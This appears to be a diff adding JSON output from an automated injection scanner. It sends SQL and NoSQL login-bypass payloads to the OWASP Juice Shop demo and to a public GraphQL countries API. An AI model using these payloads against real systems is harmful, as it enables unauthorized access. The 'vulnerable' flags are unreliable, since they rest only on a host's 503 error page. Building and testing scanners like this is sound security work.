@@ -1,0 +1,380 @@
+{
+  "sql": [
+    {
+      "agent": "sql",
+      "kind": "rest",
+      "url": "https://demo.owasp-juice.shop/rest/user/login",
+      "payload": "' OR '1'='1",
+      "status_code": null,
+      "body": {
+        "error": "HTTPSConnectionPool(host='demo.owasp-juice.shop', port=443): Max retries exceeded with url: /rest/user/login (Caused by NameResolutionError(\"HTTPSConnection(host='demo.owasp-juice.shop', port=443): Failed to resolve 'demo.owasp-juice.shop' ([Errno 11001] getaddrinfo failed)\"))"
+      },
+      "vulnerable": false,
+      "evidence": [
+        "request_error=HTTPSConnectionPool(host='demo.owasp-juice.shop', port=443): Max retries exceeded with url: /rest/user/login (Caused by NameResolutionError(\"HTTPSConnection(host='demo.owasp-juice.shop', port=443): Failed to resolve 'demo.owasp-juice.shop' ([Errno 11001] getaddrinfo failed)\"))"
+      ]
+    },
+    {
+      "agent": "sql",
+      "kind": "rest",
+      "url": "https://demo.owasp-juice.shop/rest/user/login",
+      "payload": "' OR 1=1 --",
+      "status_code": 503,
+      "body": "<!DOCTYPE html>\n<html>\n  <head>\n    <meta name=\"viewport\" content=\"width=device-width, initial-scale=1\">\n    <meta charset=\"utf-8\">\n    <title>Application Error</title>\n    <style media=\"screen\">\n      html,body,iframe {\n        margin: 0;\n        padding: 0;\n      }\n\n      html,body {\n        height: 100%;\n        overflow: hidden;\n      }\n\n      iframe {\n        width: 100%;\n        height: 100%;\n        border: 0;\n      }\n    </style>\n  </head>\n  <body>\n    <iframe src=\"https://www.herokucdn.com/error-pages/application-error.html\"></iframe>\n  </body>\n</html>",
+      "vulnerable": true,
+      "evidence": [
+        "status_code=503",
+        "body=<!DOCTYPE html>\n<html>\n  <head>\n    <meta name=\"viewport\" content=\"width=device-width, initial-scale=1\">\n    <meta charset=\"utf-8\">\n    <title>Application Error</title>\n    <style media=\"screen\">\n      html,body,iframe {\n        margin: 0;\n        padding: 0;\n      }\n\n      html,body {\n        height: 100%;\n        overflow: hidden;\n      }\n\n      iframe {\n        width: 100%;\n        height: 100%;\n        border: 0;\n      }\n    </style>\n  </head>\n  <body>\n    <iframe src=\"https://www.herokucdn.com/error-pages/application-error.html\"></iframe>\n  </body>\n</html>"
+      ]
+    },
+    {
+      "agent": "sql",
+      "kind": "rest",
+      "url": "https://demo.owasp-juice.shop/rest/user/login",
+      "payload": "admin' --",
+      "status_code": 503,
+      "body": "<!DOCTYPE html>\n<html>\n  <head>\n    <meta name=\"viewport\" content=\"width=device-width, initial-scale=1\">\n    <meta charset=\"utf-8\">\n    <title>Application Error</title>\n    <style media=\"screen\">\n      html,body,iframe {\n        margin: 0;\n        padding: 0;\n      }\n\n      html,body {\n        height: 100%;\n        overflow: hidden;\n      }\n\n      iframe {\n        width: 100%;\n        height: 100%;\n        border: 0;\n      }\n    </style>\n  </head>\n  <body>\n    <iframe src=\"https://www.herokucdn.com/error-pages/application-error.html\"></iframe>\n  </body>\n</html>",
+      "vulnerable": true,
+      "evidence": [
+        "status_code=503",
+        "body=<!DOCTYPE html>\n<html>\n  <head>\n    <meta name=\"viewport\" content=\"width=device-width, initial-scale=1\">\n    <meta charset=\"utf-8\">\n    <title>Application Error</title>\n    <style media=\"screen\">\n      html,body,iframe {\n        margin: 0;\n        padding: 0;\n      }\n\n      html,body {\n        height: 100%;\n        overflow: hidden;\n      }\n\n      iframe {\n        width: 100%;\n        height: 100%;\n        border: 0;\n      }\n    </style>\n  </head>\n  <body>\n    <iframe src=\"https://www.herokucdn.com/error-pages/application-error.html\"></iframe>\n  </body>\n</html>"
+      ]
+    },
+    {
+      "agent": "sql",
+      "kind": "rest",
+      "url": "https://demo.owasp-juice.shop/rest/user/login",
+      "payload": "\" OR \"\"=\"",
+      "status_code": 503,
+      "body": "<!DOCTYPE html>\n<html>\n  <head>\n    <meta name=\"viewport\" content=\"width=device-width, initial-scale=1\">\n    <meta charset=\"utf-8\">\n    <title>Application Error</title>\n    <style media=\"screen\">\n      html,body,iframe {\n        margin: 0;\n        padding: 0;\n      }\n\n      html,body {\n        height: 100%;\n        overflow: hidden;\n      }\n\n      iframe {\n        width: 100%;\n        height: 100%;\n        border: 0;\n      }\n    </style>\n  </head>\n  <body>\n    <iframe src=\"https://www.herokucdn.com/error-pages/application-error.html\"></iframe>\n  </body>\n</html>",
+      "vulnerable": true,
+      "evidence": [
+        "status_code=503",
+        "body=<!DOCTYPE html>\n<html>\n  <head>\n    <meta name=\"viewport\" content=\"width=device-width, initial-scale=1\">\n    <meta charset=\"utf-8\">\n    <title>Application Error</title>\n    <style media=\"screen\">\n      html,body,iframe {\n        margin: 0;\n        padding: 0;\n      }\n\n      html,body {\n        height: 100%;\n        overflow: hidden;\n      }\n\n      iframe {\n        width: 100%;\n        height: 100%;\n        border: 0;\n      }\n    </style>\n  </head>\n  <body>\n    <iframe src=\"https://www.herokucdn.com/error-pages/application-error.html\"></iframe>\n  </body>\n</html>"
+      ]
+    },
+    {
+      "agent": "sql",
+      "kind": "rest",
+      "url": "https://demo.owasp-juice.shop/rest/user/login",
+      "payload": "' UNION SELECT NULL --",
+      "status_code": 503,
+      "body": "<!DOCTYPE html>\n<html>\n  <head>\n    <meta name=\"viewport\" content=\"width=device-width, initial-scale=1\">\n    <meta charset=\"utf-8\">\n    <title>Application Error</title>\n    <style media=\"screen\">\n      html,body,iframe {\n        margin: 0;\n        padding: 0;\n      }\n\n      html,body {\n        height: 100%;\n        overflow: hidden;\n      }\n\n      iframe {\n        width: 100%;\n        height: 100%;\n        border: 0;\n      }\n    </style>\n  </head>\n  <body>\n    <iframe src=\"https://www.herokucdn.com/error-pages/application-error.html\"></iframe>\n  </body>\n</html>",
+      "vulnerable": true,
+      "evidence": [
+        "status_code=503",
+        "body=<!DOCTYPE html>\n<html>\n  <head>\n    <meta name=\"viewport\" content=\"width=device-width, initial-scale=1\">\n    <meta charset=\"utf-8\">\n    <title>Application Error</title>\n    <style media=\"screen\">\n      html,body,iframe {\n        margin: 0;\n        padding: 0;\n      }\n\n      html,body {\n        height: 100%;\n        overflow: hidden;\n      }\n\n      iframe {\n        width: 100%;\n        height: 100%;\n        border: 0;\n      }\n    </style>\n  </head>\n  <body>\n    <iframe src=\"https://www.herokucdn.com/error-pages/application-error.html\"></iframe>\n  </body>\n</html>"
+      ]
+    },
+    {
+      "agent": "sql",
+      "kind": "graphql",
+      "url": "https://countries.trevorblades.com/",
+      "payload": "' OR '1'='1",
+      "status_code": 200,
+      "body": {
+        "errors": [
+          {
+            "message": "Cannot query field \"login\" on type \"Query\".",
+            "locations": [
+              {
+                "line": 2,
+                "column": 3
+              }
+            ],
+            "extensions": {
+              "code": "GRAPHQL_VALIDATION_FAILED"
+            }
+          }
+        ]
+      },
+      "vulnerable": false,
+      "evidence": []
+    },
+    {
+      "agent": "sql",
+      "kind": "graphql",
+      "url": "https://countries.trevorblades.com/",
+      "payload": "' OR 1=1 --",
+      "status_code": 200,
+      "body": {
+        "errors": [
+          {
+            "message": "Cannot query field \"login\" on type \"Query\".",
+            "locations": [
+              {
+                "line": 2,
+                "column": 3
+              }
+            ],
+            "extensions": {
+              "code": "GRAPHQL_VALIDATION_FAILED"
+            }
+          }
+        ]
+      },
+      "vulnerable": false,
+      "evidence": []
+    },
+    {
+      "agent": "sql",
+      "kind": "graphql",
+      "url": "https://countries.trevorblades.com/",
+      "payload": "admin' --",
+      "status_code": 200,
+      "body": {
+        "errors": [
+          {
+            "message": "Cannot query field \"login\" on type \"Query\".",
+            "locations": [
+              {
+                "line": 2,
+                "column": 3
+              }
+            ],
+            "extensions": {
+              "code": "GRAPHQL_VALIDATION_FAILED"
+            }
+          }
+        ]
+      },
+      "vulnerable": false,
+      "evidence": []
+    },
+    {
+      "agent": "sql",
+      "kind": "graphql",
+      "url": "https://countries.trevorblades.com/",
+      "payload": "\" OR \"\"=\"",
+      "status_code": 200,
+      "body": {
+        "errors": [
+          {
+            "message": "Cannot query field \"login\" on type \"Query\".",
+            "locations": [
+              {
+                "line": 2,
+                "column": 3
+              }
+            ],
+            "extensions": {
+              "code": "GRAPHQL_VALIDATION_FAILED"
+            }
+          }
+        ]
+      },
+      "vulnerable": false,
+      "evidence": []
+    },
+    {
+      "agent": "sql",
+      "kind": "graphql",
+      "url": "https://countries.trevorblades.com/",
+      "payload": "' UNION SELECT NULL --",
+      "status_code": 200,
+      "body": {
+        "errors": [
+          {
+            "message": "Cannot query field \"login\" on type \"Query\".",
+            "locations": [
+              {
+                "line": 2,
+                "column": 3
+              }
+            ],
+            "extensions": {
+              "code": "GRAPHQL_VALIDATION_FAILED"
+            }
+          }
+        ]
+      },
+      "vulnerable": false,
+      "evidence": []
+    }
+  ],
+  "nosql": [
+    {
+      "agent": "nosql",
+      "kind": "rest",
+      "url": "https://demo.owasp-juice.shop/rest/user/login",
+      "raw_payload": "{\"$ne\": null}",
+      "status_code": 503,
+      "body": "<!DOCTYPE html>\n<html>\n  <head>\n    <meta name=\"viewport\" content=\"width=device-width, initial-scale=1\">\n    <meta charset=\"utf-8\">\n    <title>Application Error</title>\n    <style media=\"screen\">\n      html,body,iframe {\n        margin: 0;\n        padding: 0;\n      }\n\n      html,body {\n        height: 100%;\n        overflow: hidden;\n      }\n\n      iframe {\n        width: 100%;\n        height: 100%;\n        border: 0;\n      }\n    </style>\n  </head>\n  <body>\n    <iframe src=\"https://www.herokucdn.com/error-pages/application-error.html\"></iframe>\n  </body>\n</html>",
+      "vulnerable": true,
+      "evidence": [
+        "status_code=503"
+      ]
+    },
+    {
+      "agent": "nosql",
+      "kind": "rest",
+      "url": "https://demo.owasp-juice.shop/rest/user/login",
+      "raw_payload": "{\"$gt\": \"\"}",
+      "status_code": 503,
+      "body": "<!DOCTYPE html>\n<html>\n  <head>\n    <meta name=\"viewport\" content=\"width=device-width, initial-scale=1\">\n    <meta charset=\"utf-8\">\n    <title>Application Error</title>\n    <style media=\"screen\">\n      html,body,iframe {\n        margin: 0;\n        padding: 0;\n      }\n\n      html,body {\n        height: 100%;\n        overflow: hidden;\n      }\n\n      iframe {\n        width: 100%;\n        height: 100%;\n        border: 0;\n      }\n    </style>\n  </head>\n  <body>\n    <iframe src=\"https://www.herokucdn.com/error-pages/application-error.html\"></iframe>\n  </body>\n</html>",
+      "vulnerable": true,
+      "evidence": [
+        "status_code=503"
+      ]
+    },
+    {
+      "agent": "nosql",
+      "kind": "rest",
+      "url": "https://demo.owasp-juice.shop/rest/user/login",
+      "raw_payload": "{\"$regex\": \".*\"}",
+      "status_code": 503,
+      "body": "<!DOCTYPE html>\n<html>\n  <head>\n    <meta name=\"viewport\" content=\"width=device-width, initial-scale=1\">\n    <meta charset=\"utf-8\">\n    <title>Application Error</title>\n    <style media=\"screen\">\n      html,body,iframe {\n        margin: 0;\n        padding: 0;\n      }\n\n      html,body {\n        height: 100%;\n        overflow: hidden;\n      }\n\n      iframe {\n        width: 100%;\n        height: 100%;\n        border: 0;\n      }\n    </style>\n  </head>\n  <body>\n    <iframe src=\"https://www.herokucdn.com/error-pages/application-error.html\"></iframe>\n  </body>\n</html>",
+      "vulnerable": true,
+      "evidence": [
+        "status_code=503"
+      ]
+    },
+    {
+      "agent": "nosql",
+      "kind": "graphql",
+      "url": "https://countries.trevorblades.com/",
+      "raw_payload": "{\"$ne\": null}",
+      "status_code": 200,
+      "body": {
+        "errors": [
+          {
+            "message": "Unknown type \"JSON\".",
+            "locations": [
+              {
+                "line": 1,
+                "column": 24
+              }
+            ],
+            "extensions": {
+              "code": "GRAPHQL_VALIDATION_FAILED"
+            }
+          },
+          {
+            "message": "Unknown type \"JSON\".",
+            "locations": [
+              {
+                "line": 1,
+                "column": 42
+              }
+            ],
+            "extensions": {
+              "code": "GRAPHQL_VALIDATION_FAILED"
+            }
+          },
+          {
+            "message": "Cannot query field \"login\" on type \"Query\".",
+            "locations": [
+              {
+                "line": 2,
+                "column": 3
+              }
+            ],
+            "extensions": {
+              "code": "GRAPHQL_VALIDATION_FAILED"
+            }
+          }
+        ]
+      },
+      "vulnerable": false,
+      "evidence": []
+    },
+    {
+      "agent": "nosql",
+      "kind": "graphql",
+      "url": "https://countries.trevorblades.com/",
+      "raw_payload": "{\"$gt\": \"\"}",
+      "status_code": 200,
+      "body": {
+        "errors": [
+          {
+            "message": "Unknown type \"JSON\".",
+            "locations": [
+              {
+                "line": 1,
+                "column": 24
+              }
+            ],
+            "extensions": {
+              "code": "GRAPHQL_VALIDATION_FAILED"
+            }
+          },
+          {
+            "message": "Unknown type \"JSON\".",
+            "locations": [
+              {
+                "line": 1,
+                "column": 42
+              }
+            ],
+            "extensions": {
+              "code": "GRAPHQL_VALIDATION_FAILED"
+            }
+          },
+          {
+            "message": "Cannot query field \"login\" on type \"Query\".",
+            "locations": [
+              {
+                "line": 2,
+                "column": 3
+              }
+            ],
+            "extensions": {
+              "code": "GRAPHQL_VALIDATION_FAILED"
+            }
+          }
+        ]
+      },
+      "vulnerable": false,
+      "evidence": []
+    },
+    {
+      "agent": "nosql",
+      "kind": "graphql",
+      "url": "https://countries.trevorblades.com/",
+      "raw_payload": "{\"$regex\": \".*\"}",
+      "status_code": 200,
+      "body": {
+        "errors": [
+          {
+            "message": "Unknown type \"JSON\".",
+            "locations": [
+              {
+                "line": 1,
+                "column": 24
+              }
+            ],
+            "extensions": {
+              "code": "GRAPHQL_VALIDATION_FAILED"
+            }
+          },
+          {
+            "message": "Unknown type \"JSON\".",
+            "locations": [
+              {
+                "line": 1,
+                "column": 42
+              }
+            ],
+            "extensions": {
+              "code": "GRAPHQL_VALIDATION_FAILED"
+            }
+          },
+          {
+            "message": "Cannot query field \"login\" on type \"Query\".",
+            "locations": [
+              {
+                "line": 2,
+                "column": 3
+              }
+            ],
+            "extensions": {
+              "code": "GRAPHQL_VALIDATION_FAILED"
+            }
+          }
+        ]
+      },
+      "vulnerable": false,
+      "evidence": []
+    }
+  ]
+}
